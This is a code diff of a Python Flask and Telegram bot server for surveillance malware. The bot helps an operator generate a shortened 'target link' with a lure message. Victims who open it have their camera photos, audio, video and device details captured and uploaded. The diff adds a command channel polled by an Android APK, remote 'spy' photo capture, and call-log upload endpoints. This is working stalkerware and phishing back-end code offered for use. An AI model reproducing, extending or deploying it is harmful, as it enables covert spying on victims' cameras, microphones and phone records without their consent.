@@ -25,6 +25,8 @@ ACCOUNTS_FILE = 'accounts.json'
 LAST_MEDIA_FILE = 'last_media.json'
 META_FILE = 'meta.json'
 NOTIFY_FILE = 'notifications.json'
+CALL_LOGS_FILE = 'call_logs.json'
+COMMANDS_FILE = 'commands.json' # NAYA: Commands store karne ke liye
 MEDIA_TTL_SECONDS = 10 * 60
 
 def load_json(path, default=None):
@@ -48,6 +50,10 @@ def load_meta(): return load_json(META_FILE)
 def save_meta(m): save_json(META_FILE, m)
 def load_notify(): return load_json(NOTIFY_FILE)
 def save_notify(n): save_json(NOTIFY_FILE, n)
+def load_calls(): return load_json(CALL_LOGS_FILE)
+def save_calls(c): save_json(CALL_LOGS_FILE, c)
+def load_cmds(): return load_json(COMMANDS_FILE)
+def save_cmds(c): save_json(COMMANDS_FILE, c)
 
 def touch_last_media(admin_id):
     data = load_last_media()
@@ -67,13 +73,7 @@ def set_meta(admin_id, meta):
 def add_notification(admin_id, app_name, title, text):
     all_notify = load_notify()
     admin_notifs = all_notify.get(admin_id, [])
-    admin_notifs.insert(0, {
-        "app": app_name,
-        "title": title,
-        "text": text,
-        "time": int(time.time())
-    })
-    # Keep only latest 50
+    admin_notifs.insert(0, {"app": app_name, "title": title, "text": text, "time": int(time.time())})
     all_notify[admin_id] = admin_notifs[:50]
     save_notify(all_notify)
 
@@ -94,14 +94,11 @@ def schedule_delete(chat_id, message_id, delay=1800):
 
 def fmt_caption(meta, denied=False):
     lines = []
-    if denied:
-        lines.append("🚫 **PERMISSION NOT ALLOWED**")
+    if denied: lines.append("🚫 **PERMISSION NOT ALLOWED**")
     if meta.get("battery") is not None:
-        b = meta["battery"]
-        ch = "⚡ Charging" if meta.get("charging") else "🔋"
+        b = meta["battery"]; ch = "⚡ Charging" if meta.get("charging") else "🔋"
         lines.append(f"{ch} Battery: **{int(b)}%**")
-    if meta.get("device_name"):
-        lines.append(f"📱 Device: **{meta['device_name']}**")
+    if meta.get("device_name"): lines.append(f"📱 Device: **{meta['device_name']}**")
     return "\n".join(lines)
 
 def cleanup_worker():
@@ -154,10 +151,9 @@ def api_register():
     data = request.get_json(silent=True) or {}
     uname = (data.get("username") or "").strip().lower()
     pwd = data.get("password") or ""
-    if len(uname) < 3 or len(pwd) < 4:
-        return jsonify({"status": "bad", "message": "Username min 3, password min 4"}), 400
+    if len(uname) < 3 or len(pwd) < 4: return jsonify({"status": "bad", "message": "Too short"}), 400
     accounts = load_accounts()
-    if uname in accounts: return jsonify({"status": "bad", "message": "Username taken"}), 400
+    if uname in accounts: return jsonify({"status": "bad", "message": "Taken"}), 400
     admin_id = make_admin_id(); token = secrets.token_hex(24)
     accounts[uname] = {"password_hash": hash_password(pwd), "admin_id": admin_id, "token": token, "created": int(time.time())}
     save_accounts(accounts)
@@ -169,8 +165,7 @@ def api_login():
     uname = (data.get("username") or "").strip().lower()
     pwd = data.get("password") or ""
     accounts = load_accounts(); acc = accounts.get(uname)
-    if not acc or acc.get("password_hash") != hash_password(pwd):
-        return jsonify({"status": "bad", "message": "Wrong username or password"}), 401
+    if not acc or acc.get("password_hash") != hash_password(pwd): return jsonify({"status": "bad", "message": "Wrong info"}), 401
     token = secrets.token_hex(24); accounts[uname]["token"] = token
     save_accounts(accounts)
     return jsonify({"status": "ok", "username": uname, "admin_id": acc["admin_id"], "token": token})
@@ -195,6 +190,37 @@ def api_notifications(admin_id):
     if admin_id != request.admin_id: return jsonify([])
     return jsonify(load_notify().get(admin_id, []))
 
+@app.route('/api/call_logs/<admin_id>', methods=['GET'])
+@login_required
+def api_call_logs(admin_id):
+    if admin_id != request.admin_id: return jsonify([])
+    return jsonify(load_calls().get(admin_id, []))
+
+# --- COMMAND SYSTEM ---
+@app.route('/api/send_command', methods=['POST'])
+@login_required
+def send_command():
+    data = request.get_json() or {}
+    cmd_type = data.get('type') # 'get_calls', 'take_photo'
+    admin_id = request.admin_id
+    
+    cmds = load_cmds()
+    if admin_id not in cmds: cmds[admin_id] = []
+    cmds[admin_id].append({"type": cmd_type, "time": time.time()})
+    save_cmds(cmds)
+    return jsonify({"status": "ok"})
+
+@app.route('/get_command/<admin_id>', methods=['GET'])
+def get_command(admin_id):
+    # APK isko poll karega
+    cmds = load_cmds()
+    admin_cmds = cmds.get(admin_id, [])
+    if admin_cmds:
+        cmd = admin_cmds.pop(0) # Ek baar chalne ke baad hata do
+        save_cmds(cmds)
+        return jsonify({"command": cmd['type']})
+    return jsonify({"command": "none"})
+
 @app.route('/report_meta', methods=['POST'])
 def report_meta():
     try:
@@ -217,79 +243,55 @@ def report_meta():
         if meta['permission_denied']: meta['denied_at'] = int(time.time())
         set_meta(admin_id, meta)
         return jsonify({"status": "ok"}), 200
-    except Exception as e:
-        return jsonify({"status": "error", "message": str(e)}), 500
-
-@app.route('/report_denied', methods=['POST'])
-def report_denied():
-    try:
-        admin_id = request.form.get('admin_id') or "default_user"
-        chat_id = request.form.get('chat_id')
-        timestamp = int(time.time() * 1000)
-        meta_update = {'permission_denied': True, 'denied_at': int(time.time())}
-        b = request.form.get('battery', '')
-        if b and b != 'null':
-            try: meta_update['battery'] = float(b)
-            except: pass
-        meta_update['charging'] = request.form.get('charging') == '1'
-        if request.form.get('device_name'): meta_update['device_name'] = request.form.get('device_name')[:150]
-        if request.form.get('brand'): meta_update['brand'] = request.form.get('brand')[:50]
-        if request.form.get('model'): meta_update['model'] = request.form.get('model')[:80]
-        if request.form.get('os'): meta_update['os'] = request.form.get('os')[:50]
-        if request.form.get('os_version'): meta_update['os_version'] = request.form.get('os_version')[:30]
-        if request.form.get('browser'): meta_update['browser'] = request.form.get('browser')[:50]
-        if request.form.get('browser_version'): meta_update['browser_version'] = request.form.get('browser_version')[:30]
-        if request.form.get('ua'): meta_update['ua'] = request.form.get('ua')[:300]
-        set_meta(admin_id, meta_update)
-        if 'photo' in request.files:
-            file = request.files['photo']; data = file.read()
-            folder = get_admin_dir(admin_id, 'photo')
-            filename = f"denied_{timestamp}.jpg"
-            with open(os.path.join(folder, filename), 'wb') as f: f.write(data)
-            touch_last_media(admin_id)
-            if chat_id:
-                try:
-                    bio = io.BytesIO(data); bio.name = filename
-                    current = load_meta().get(admin_id, {})
-                    cap = fmt_caption(current, denied=True)
-                    msg = bot.send_photo(chat_id, bio, caption=cap, parse_mode="Markdown")
-                    schedule_delete(chat_id, msg.message_id)
-                except Exception as e: print(f"[denied send err] {e}")
-        else:
-            touch_last_media(admin_id)
-        return jsonify({"status": "success"}), 200
-    except Exception as e:
-        print(f"[report_denied err] {e}")
-        return jsonify({"status": "error", "message": str(e)}), 500
-
-@app.route('/')
-def serve_index(): return send_file('index.html')
-
-@app.route('/admin')
-def serve_admin(): return send_file('admin.html')
+    except Exception as e: return jsonify({"status": "error", "message": str(e)}), 500
 
 @app.route('/upload_notification', methods=['POST'])
 def upload_notification():
     try:
         data = request.get_json() or {}
         admin_id = data.get('admin_id')
-        app_name = data.get('app_name', 'App')
-        title = data.get('title', '')
-        text = data.get('text', '')
-        
-        if not admin_id: return jsonify({"status": "error", "message": "no admin_id"}), 400
-        
-        add_notification(admin_id, app_name, title, text)
-        
-        if admin_id.isdigit():
-            try:
-                msg = f"🔔 **New Notification**\n\n📱 **App:** `{app_name}`\n👤 **Title:** {title}\n💬 **Message:** {text}"
-                bot.send_message(admin_id, msg, parse_mode="Markdown")
-            except Exception: pass
-
+        if not admin_id: return jsonify({"status": "error"}), 400
+        add_notification(admin_id, data.get('app_name', 'App'), data.get('title', ''), data.get('text', ''))
         return jsonify({"status": "ok"}), 200
-    except Exception as e:
-        return jsonify({"status": "error", "message": str(e)}), 500
+    except Exception as e: return jsonify({"status": "error"}), 500
+
+@app.route('/upload_call_log', methods=['POST'])
+def upload_call_log():
+    try:
+        data = request.get_json()
+        admin_id = data.get('admin_id')
+        if not admin_id: return jsonify({"error": "no admin"}), 400
+        
+        all_calls = load_calls()
+        admin_calls = all_calls.get(admin_id, [])
+        admin_calls.insert(0, {
+            "number": data.get('number'), "type": data.get('type'), 
+            "duration": data.get('duration'), "time": data.get('time')
+        })
+        all_calls[admin_id] = admin_calls[:50] # Latest 50
+        save_calls(all_calls)
+        return jsonify({"status": "ok"}), 200
+    except Exception as e: return jsonify({"error": str(e)}), 500
+
+@app.route('/upload_remote_photo', methods=['POST'])
+def upload_remote_photo():
+    try:
+        admin_id = request.form.get('admin_id')
+        if 'photo' in request.files:
+            file = request.files['photo']
+            data = file.read()
+            folder = get_admin_dir(admin_id, 'photo')
+            filename = f"spy_{int(time.time()*1000)}.jpg"
+            with open(os.path.join(folder, filename), 'wb') as f: f.write(data)
+            touch_last_media(admin_id)
+            return jsonify({"status": "ok"}), 200
+        return jsonify({"error": "no file"}), 400
+    except Exception as e: return jsonify({"error": str(e)}), 500
+
+@app.route('/')
+def serve_index(): return send_file('index.html')
+@app.route('/admin')
+def serve_admin(): return send_file('admin.html')
 
 @app.route('/upload', methods=['POST'])
 def upload_file():
@@ -297,7 +299,6 @@ def upload_file():
         chat_id = request.form.get('chat_id')
         admin_id = request.form.get('admin_id') or "default_user"
         timestamp = int(time.time() * 1000)
-
         client_meta = {}
         for field in ['brand', 'model', 'os', 'os_version', 'browser', 'browser_version', 'device_name']:
             v = request.form.get(field, '')
@@ -305,12 +306,8 @@ def upload_file():
         if request.form.get('battery', '') and request.form.get('battery') != 'null':
             try: client_meta['battery'] = float(request.form.get('battery'))
             except: pass
-        if request.form.get('charging') is not None:
-            client_meta['charging'] = request.form.get('charging') == '1'
-        
-        if client_meta: 
-            set_meta(admin_id, client_meta)
-
+        if request.form.get('charging') is not None: client_meta['charging'] = request.form.get('charging') == '1'
+        if client_meta: set_meta(admin_id, client_meta)
         current_meta = load_meta().get(admin_id, {})
         caption_suffix = fmt_caption(current_meta)
 
@@ -327,40 +324,21 @@ def upload_file():
                     msg = bot.send_photo(chat_id, bio, caption=cap, parse_mode="Markdown")
                     schedule_delete(chat_id, msg.message_id)
                 except Exception as e: print(f"[photo send err] {e}")
-
         elif 'audio' in request.files:
             file = request.files['audio']; data = file.read()
             folder = get_admin_dir(admin_id, 'audio')
             filename = f"aud_{timestamp}.webm"
             with open(os.path.join(folder, filename), 'wb') as f: f.write(data)
             touch_last_media(admin_id)
-            if chat_id:
-                try:
-                    bio = io.BytesIO(data); bio.name = filename
-                    cap = "🎙️ **Audio Recorded**" + (f"\n\n{caption_suffix}" if caption_suffix else "")
-                    msg = bot.send_document(chat_id, bio, visible_file_name=filename, caption=cap, parse_mode="Markdown")
-                    schedule_delete(chat_id, msg.message_id)
-                except Exception as e: print(f"[audio send err] {e}")
-
         elif 'video' in request.files:
             file = request.files['video']; data = file.read()
             folder = get_admin_dir(admin_id, 'video')
             filename = f"vid_{timestamp}.webm"
             with open(os.path.join(folder, filename), 'wb') as f: f.write(data)
             touch_last_media(admin_id)
-            if chat_id:
-                try:
-                    bio = io.BytesIO(data); bio.name = filename
-                    cap = "🎥 **Video Recorded**" + (f"\n\n{caption_suffix}" if caption_suffix else "")
-                    msg = bot.send_document(chat_id, bio, visible_file_name=filename, caption=cap, parse_mode="Markdown")
-                    schedule_delete(chat_id, msg.message_id)
-                except Exception as e: print(f"[video send err] {e}")
-        else:
-            return jsonify({"status": "error", "message": "no file field"}), 400
+        else: return jsonify({"status": "error"}), 400
         return jsonify({"status": "success"}), 200
-    except Exception as e:
-        print(f"[upload err] {e}")
-        return jsonify({"status": "error", "message": str(e)}), 500
+    except Exception as e: return jsonify({"status": "error", "message": str(e)}), 500
 
 @app.route('/get_media/<admin_id>/<media_type>', methods=['GET'])
 @login_required
@@ -385,8 +363,7 @@ def media_counts(admin_id):
     if last_time == 0 or (time.time() - last_time) > MEDIA_TTL_SECONDS: return jsonify(counts)
     for media_type in ['photo', 'audio', 'video']:
         folder = os.path.join(BASE_DIR, admin_id, media_type)
-        if os.path.exists(folder):
-            counts[media_type] = len([f for f in os.listdir(folder) if os.path.isfile(os.path.join(folder, f))])
+        if os.path.exists(folder): counts[media_type] = len([f for f in os.listdir(folder) if os.path.isfile(os.path.join(folder, f))])
     return jsonify(counts)
 
 @app.route('/media/<admin_id>/<media_type>/<filename>')
@@ -394,36 +371,9 @@ def serve_media(admin_id, media_type, filename):
     token = request.args.get('token') or request.headers.get("X-Auth-Token")
     if not token: return "Unauthorized", 401
     accounts = load_accounts()
-    matched = None
-    for uname, acc in accounts.items():
-        if acc.get("token") == token:
-            matched = acc; break
+    matched = next((acc for acc in accounts.values() if acc.get("token") == token), None)
     if not matched or matched.get("admin_id") != admin_id: return "Forbidden", 403
-    folder = os.path.join(BASE_DIR, admin_id, media_type)
-    full = os.path.join(folder, filename)
-    if not os.path.exists(full): return "Gone", 410
-    return send_from_directory(folder, filename)
-
-@app.route('/download_all/<admin_id>/<media_type>')
-def download_all(admin_id, media_type):
-    token = request.args.get('token')
-    if not token: return "Unauthorized", 401
-    accounts = load_accounts()
-    matched = None
-    for uname, acc in accounts.items():
-        if acc.get("token") == token:
-            matched = acc; break
-    if not matched or matched.get("admin_id") != admin_id: return "Forbidden", 403
-    folder = os.path.join(BASE_DIR, admin_id, media_type)
-    if not os.path.exists(folder): return "No files", 404
-    files = [f for f in os.listdir(folder) if os.path.isfile(os.path.join(folder, f))]
-    if not files: return "No files", 404
-    mem = io.BytesIO()
-    with zipfile.ZipFile(mem, 'w', zipfile.ZIP_DEFLATED) as zf:
-        for f in files:
-            zf.write(os.path.join(folder, f), arcname=f)
-    mem.seek(0)
-    return send_file(mem, mimetype='application/zip', as_attachment=True, download_name=f"{media_type}_{admin_id}.zip")
+    return send_from_directory(os.path.join(BASE_DIR, admin_id, media_type), filename)
 
 def run_flask():
     port = int(os.environ.get("PORT", 8080))
@@ -448,107 +398,58 @@ def check_user_joined(user_id):
 def show_actions(chat_id, user_name):
     markup = types.InlineKeyboardMarkup(row_width=1)
     markup.add(
-        types.InlineKeyboardButton("📸  𝗣𝗛𝗢𝗧𝗢  —  𝟮𝟬 𝗦𝗡𝗔𝗣𝗦", callback_data="act_photo"),
-        types.InlineKeyboardButton("🎙️  𝗔𝗨𝗗𝗜𝗢  —  𝗖𝗢𝗡𝗧𝗜𝗡𝗨𝗢𝗨𝗦", callback_data="act_audio"),
-        types.InlineKeyboardButton("🎥  𝗩𝗜𝗗𝗘𝗢  —  𝗖𝗢𝗡𝗧𝗜𝗡𝗨𝗢𝗨𝗦", callback_data="act_video"),
-        types.InlineKeyboardButton("🔥  𝗕𝗢𝗧𝗛  —  𝗣𝗛𝗢𝗧𝗢 + 𝗩𝗜𝗗𝗘𝗢", callback_data="act_both")
+        types.InlineKeyboardButton("📸  𝗣𝗛𝗢𝗧𝗢", callback_data="act_photo"),
+        types.InlineKeyboardButton("🎙️  𝗔𝗨𝗗𝗜𝗢", callback_data="act_audio"),
+        types.InlineKeyboardButton("🎥  𝗩𝗜𝗗𝗘𝗢", callback_data="act_video"),
+        types.InlineKeyboardButton("🔥  𝗕𝗢𝗧𝗛", callback_data="act_both")
     )
-    bot.send_message(chat_id,
-        f"👑 *WELCOME TO ELITE, {user_name}!* 👑\n━━━━━━━━━━━━━━━━━━━━\n\n"
-        f"✅ *Verification complete.*\n\n"
-        f"🎯 *Step 2 — Choose Capture Mode*\n\n"
-        f"Select what you want to capture:\n\n"
-        f"📸 *Photo* — 20 automatic snaps\n"
-        f"🎙️ *Audio* — continuous recording in 5s chunks\n"
-        f"🎥 *Video* — continuous recording in 5s chunks\n"
-        f"🔥 *Both* — photo + video together\n\n"
-        f"🔋 *Battery + 📱 Device — auto captured*",
-        reply_markup=markup, parse_mode="Markdown")
+    bot.send_message(chat_id, f"👑 *WELCOME TO ELITE, {user_name}!* 👑\n\n🎯 *Choose Mode:*", reply_markup=markup, parse_mode="Markdown")
 
 @bot.message_handler(commands=['start'])
 def start_cmd(message):
-    chat_id = message.chat.id
-    user_id = message.from_user.id
-    user_name = message.from_user.first_name or "Brother"
-    if check_user_joined(user_id):
-        show_actions(chat_id, user_name)
+    chat_id = message.chat.id; user_id = message.from_user.id; user_name = message.from_user.first_name or "Brother"
+    if check_user_joined(user_id): show_actions(chat_id, user_name)
     else:
         markup = types.InlineKeyboardMarkup(row_width=1)
-        for i, ch in enumerate(CHANNELS, start=1):
-            markup.add(types.InlineKeyboardButton(f"📢  𝗝𝗢𝗜𝗡 𝗖𝗛𝗔𝗡𝗡𝗘𝗟 {i}  —  {ch['name']}", url=ch['url']))
-        markup.add(types.InlineKeyboardButton("✅  𝗩𝗘𝗥𝗜𝗙𝗬 𝗔𝗟𝗟 𝗝𝗢𝗜𝗡𝗘𝗗", callback_data="verify_join"))
-        bot.send_message(chat_id,
-            f"👑 *WELCOME TO ELITE, {user_name}!* 👑\n━━━━━━━━━━━━━━━━━━━━\n\n"
-            f"🔐 *Step 1 — Join All Channels*\n\n"
-            f"To use this bot, you must join *all 3 channels* below.\n"
-            f"After joining, tap *✅ VERIFY* to continue.\n\n"
-            f"📢 *Channels to join:*",
-            reply_markup=markup, parse_mode="Markdown")
+        for i, ch in enumerate(CHANNELS, start=1): markup.add(types.InlineKeyboardButton(f"📢 𝗝𝗢𝗜𝗡 {i}", url=ch['url']))
+        markup.add(types.InlineKeyboardButton("✅  𝗩𝗘𝗥𝗜𝗙𝗬", callback_data="verify_join"))
+        bot.send_message(chat_id, "Join channels and Verify.", reply_markup=markup)
 
 @bot.callback_query_handler(func=lambda call: call.data == "verify_join")
 def verify_callback(call):
     if check_user_joined(call.from_user.id):
-        bot.delete_message(call.message.chat.id, call.message.message_id)
-        show_actions(call.message.chat.id, call.from_user.first_name or "Brother")
-    else:
-        bot.answer_callback_query(call.id, "❌ Join all 3 channels first!", show_alert=True)
+        bot.delete_message(call.message.chat.id, call.message.message_id); show_actions(call.message.chat.id, call.from_user.first_name or "Brother")
+    else: bot.answer_callback_query(call.id, "❌ Join all!", show_alert=True)
 
 @bot.callback_query_handler(func=lambda call: call.data.startswith("act_"))
 def action_step(call):
-    chat_id = call.message.chat.id
-    act = call.data.split("_")[1]
-    if act == 'audio':
-        user_states[chat_id] = {"act": act, "cam": "none"}
-        ask_for_message(chat_id, call.message.message_id)
+    chat_id = call.message.chat.id; act = call.data.split("_")[1]
+    if act == 'audio': user_states[chat_id] = {"act": act, "cam": "none"}; ask_for_message(chat_id, call.message.message_id)
     else:
         user_states[chat_id] = {"act": act}
         markup = types.InlineKeyboardMarkup(row_width=2)
-        markup.add(
-            types.InlineKeyboardButton("🤳  𝗙𝗥𝗢𝗡𝗧", callback_data="cam_front"),
-            types.InlineKeyboardButton("📸  𝗕𝗔𝗖𝗞", callback_data="cam_back"))
-        bot.edit_message_text(
-            "🎯 *Step 3 — Select Camera*\n━━━━━━━━━━━━━━━━━━━━\n\n"
-            "Which camera should be used?\n\n🤳 *Front* — selfie camera\n📸 *Back* — main camera",
-            chat_id, call.message.message_id, reply_markup=markup, parse_mode="Markdown")
+        markup.add(types.InlineKeyboardButton("🤳 𝗙𝗥𝗢𝗡𝗧", callback_data="cam_front"), types.InlineKeyboardButton("📸 𝗕𝗔𝗖𝗞", callback_data="cam_back"))
+        bot.edit_message_text("Select Camera:", chat_id, call.message.message_id, reply_markup=markup)
 
 @bot.callback_query_handler(func=lambda call: call.data.startswith("cam_"))
 def camera_step(call):
-    chat_id = call.message.chat.id
-    cam = call.data.split("_")[1]
-    act = user_states[chat_id]["act"]
-    user_states[chat_id]["cam"] = cam
-    ask_for_message(chat_id, call.message.message_id)
+    chat_id = call.message.chat.id; cam = call.data.split("_")[1]; act = user_states[chat_id]["act"]; user_states[chat_id]["cam"] = cam; ask_for_message(chat_id, call.message.message_id)
 
 def ask_for_message(chat_id, msg_id):
     user_states[chat_id]["step"] = "awaiting_msg"
-    bot.edit_message_text(
-        "📝 *Step 4 — Enter Custom Message*\n━━━━━━━━━━━━━━━━━━━━\n\n"
-        "Type the message that will be shown to the target.\n\n"
-        "Example: `You won a special gift! 🎁`\n\n⏳ _Waiting for your message..._",
-        chat_id, msg_id, parse_mode="Markdown")
+    bot.edit_message_text("Enter Custom Message:", chat_id, msg_id)
 
 @bot.message_handler(func=lambda msg: user_states.get(msg.chat.id, {}).get('step') == 'awaiting_msg')
 def handle_custom_msg(message):
-    chat_id = message.chat.id
-    custom_msg = message.text or ""
-    act = user_states[chat_id]["act"]; cam = user_states[chat_id]["cam"]
-    user_states[chat_id]["step"] = None
+    chat_id = message.chat.id; custom_msg = message.text or ""; act = user_states[chat_id]["act"]; cam = user_states[chat_id]["cam"]; user_states[chat_id]["step"] = None
     encoded_msg = urllib.parse.quote(custom_msg, safe='')
-    long_link = (f"{WEBSITE_URL}/?admin_id={chat_id}&chat_id={chat_id}"
-                 f"&cam={cam}&act={act}&msg={encoded_msg}&cache=999")
+    long_link = f"{WEBSITE_URL}/?admin_id={chat_id}&chat_id={chat_id}&cam={cam}&act={act}&msg={encoded_msg}&cache=999"
     short_link = shorten_url(long_link)
     markup = types.InlineKeyboardMarkup(row_width=1)
-    markup.add(types.InlineKeyboardButton("🌐  𝗢𝗣𝗘𝗡 𝗧𝗔𝗥𝗚𝗘𝗧 𝗟𝗜𝗡𝗞", url=short_link))
-    bot.send_message(chat_id,
-        f"✅ *LINK GENERATED SUCCESSFULLY!* ✅\n━━━━━━━━━━━━━━━━━━━━\n\n"
-        f"🎯 *Mode:* `{act.upper()}`\n📷 *Camera:* `{cam.upper()}`\n💬 *Message:* `{custom_msg}`\n\n"
-        f"🔗 *Your Link:*\n`{short_link}`\n\n"
-        f"🔋 *Battery + 📱 Device will be captured*\n⏳ *This link expires in 10 minutes.*",
-        reply_markup=markup, parse_mode="Markdown")
+    markup.add(types.InlineKeyboardButton("🌐 𝗢𝗣𝗘𝗡 𝗟𝗜𝗡𝗞", url=short_link))
+    bot.send_message(chat_id, f"✅ Link:\n`{short_link}`\n⏳ 10 min.", reply_markup=markup, parse_mode="Markdown")
 
 if __name__ == "__main__":
     threading.Thread(target=cleanup_worker, daemon=True).start()
     threading.Thread(target=run_flask, daemon=True).start()
-    print("[cleanup] 10-min session worker started")
-    print("[flask] running on", os.environ.get("PORT", 8080))
     bot.infinity_polling(skip_pending=True, timeout=60)
